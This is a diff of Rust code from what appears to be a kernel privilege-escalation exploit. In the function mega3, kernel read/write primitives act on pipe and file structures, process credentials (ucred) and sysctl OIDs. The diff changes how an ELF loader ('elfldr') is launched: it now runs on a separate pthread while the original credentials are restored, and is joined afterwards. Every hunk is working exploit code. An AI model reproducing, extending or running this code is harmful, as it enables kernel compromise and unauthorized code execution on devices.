@@ -16,7 +16,8 @@ type SocketFn = unsafe extern "C" fn(i32, i32, i32) -> i32;
 type SetsockoptFn = unsafe extern "C" fn(i32, i32, i32, *const u8, i32) -> i32;
 type JitshmFn = unsafe extern "C" fn(*const u8, u64, i32) -> i32;
 type MmapFn = unsafe extern "C" fn(*mut u8, u64, i32, i32, i32, u64) -> *mut u8;
-type ElfldrEntryFn = unsafe extern "C" fn(*mut ElfldrArgs) -> i32;
+type PthreadCreateFn = unsafe extern "C" fn(*mut u64, *mut u8, *mut u8, *mut u8) -> i32;
+type PthreadJoinFn = unsafe extern "C" fn(u64, *mut *mut u8) -> i32;
 
 const FDS: u64 = 0x30;
 const PAGE_SIZE: u64 = 0x4000;
@@ -288,10 +289,12 @@ pub unsafe extern "C" fn mega3(args: *mut u8) -> i32 {
     let fn_dlsym: *mut u8 = rd::<u64>(a, 0x100) as *mut u8;
     let lk_socket: SocketFn = rd(a, 0x148);
     let lk_setsockopt: SetsockoptFn = rd(a, 0x150);
+    let pt_create: PthreadCreateFn = rd(a, 0x158);
+    let pt_join: PthreadJoinFn = rd(a, 0x160);
     let ucred_addr: u64 = rd(a, 0x108);
     let orig_ucred = a.add(0x110) as *const u32;
 
-    let ids = a.add(0x158) as *mut u32;
+    let ids = a.add(0x168) as *mut u32;
     let fds_arr = ids.add(nids as usize);
     let out = fds_arr.add(nfds as usize) as *mut u8;
 
@@ -450,7 +453,7 @@ pub unsafe extern "C" fn mega3(args: *mut u8) -> i32 {
     let rpipe_fp = rw.kr64(ofiles + rwpipe[0] as u64 * FDS, chi);
     let rpipe_f_data = rw.kr64(rpipe_fp, chi);
 
-    // ── Launch elfldr ──
+    // ── Spawn elfldr on its own thread ──
     let mut payloadout: i32 = 0;
     let mut elfldr_args = ElfldrArgs {
         dlsym: fn_dlsym,
@@ -460,12 +463,20 @@ pub unsafe extern "C" fn mega3(args: *mut u8) -> i32 {
         kernel_data_base,
         payloadout: &mut payloadout,
     };
-    let elfldr_entry: ElfldrEntryFn = core::mem::transmute(entry_addr);
-    let elfldr_rv = elfldr_entry(&mut elfldr_args);
-    wr::<i32>(out, 0x2C, elfldr_rv);
-    wr::<i32>(out, 0x34, payloadout);
+    let mut thread_handle: u64 = 0;
+    let pcr = pt_create(
+        &mut thread_handle,
+        ptr::null_mut(),
+        entry_addr as *mut u8,
+        &mut elfldr_args as *mut ElfldrArgs as *mut u8,
+    );
+    if pcr != 0 {
+        wr::<i32>(out, 0x2C, pcr);
+        wr::<i32>(out, 0x30, -30);
+        return -30;
+    }
 
-    // ── Restore ucred ──
+    // ── Restore ucred while elfldr runs on its thread ──
     kw32_ucred(&rw, ucred_addr, orig_ucred, chi);
 
     // ── OID restore (kills sysctl R/W) ──
@@ -494,6 +505,11 @@ pub unsafe extern "C" fn mega3(args: *mut u8) -> i32 {
     rw.kw32(aa, *sa.add(0), chi);
     rw.kw32(aa + 4, *sa.add(1), chi);
     rw.kw32(ak - 0x1C + 0x5C, 0, chi);
+
+    // ── Wait for elfldr thread ──
+    pt_join(thread_handle, ptr::null_mut());
+    wr::<i32>(out, 0x2C, payloadout);
+    wr::<i32>(out, 0x34, (thread_handle & 0xFFFFFFFF) as i32);
 
     wr::<i32>(out, 0x30, 0);
     0
